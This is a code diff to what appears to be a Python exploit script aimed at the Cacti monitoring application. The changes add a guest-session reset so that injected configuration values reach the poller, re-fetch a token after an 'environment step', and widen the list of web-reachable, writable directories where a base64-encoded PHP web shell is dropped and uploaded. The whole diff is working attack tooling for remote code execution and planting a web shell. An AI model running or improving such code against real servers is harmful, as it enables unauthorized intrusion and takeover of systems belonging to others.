@@ -162,8 +162,14 @@ class Target:
     def post(self, path: str, data: dict) -> requests.Response:
         return self.session.post(self.base + path, data=data, timeout=self.timeout)
 
-    def url(self, path: str) -> str:
-        return self.base + path
+    def reset_session(self) -> None:
+        """Cacti caches read_config_option() per web session; a fresh guest
+        session is required before the poller sees values we just wrote."""
+        self.session.cookies.clear()
+        try:
+            self.get("/graph_view.php?action=preview&page=1")
+        except requests.RequestException:
+            pass
 
 
 def grab_token(t: Target) -> tuple[str | None, str]:
@@ -333,6 +339,13 @@ class Exploit:
         )
         console.print("  data_local.host_id aligned with poller_item")
 
+        self.t.reset_session()
+        self.token, self.mode = grab_token(self.t)
+        if not self.token:
+            fail("guest session lost after the environment step.", "re-run with -A to check.")
+            raise SystemExit(3)
+        console.print("  session restarted so the config cache is fresh")
+
     # -- drop ---------------------------------------------------------------
     def drop_command(self, file: str) -> str:
         b64 = base64.b64encode(SHELL_PHP.encode()).decode()
@@ -357,7 +370,13 @@ class Exploit:
             return ["C:/xampp/htdocs" + tail, "C:/inetpub/wwwroot" + tail]
         roots = ["/var/www/html", "/var/www", "/srv/http", "/usr/share/cacti",
                  "/var/lib/cacti", "/opt/cacti", "/data"]
-        return [r + tail for r in roots] + ["/tmp"]
+        out = [r + tail for r in roots]
+        if path:
+            out.append("/" + path)          # absolute app path, e.g. /cacti
+        # Cacti keeps cache/ web-reachable and writable by the web user
+        out += [r + "/cache" for r in list(out)]
+        out += [r + "/log" for r in list(out)[:len(roots)]]
+        return out + ["/tmp"]
 
     def upload(self) -> str | None:
         shell_url = None
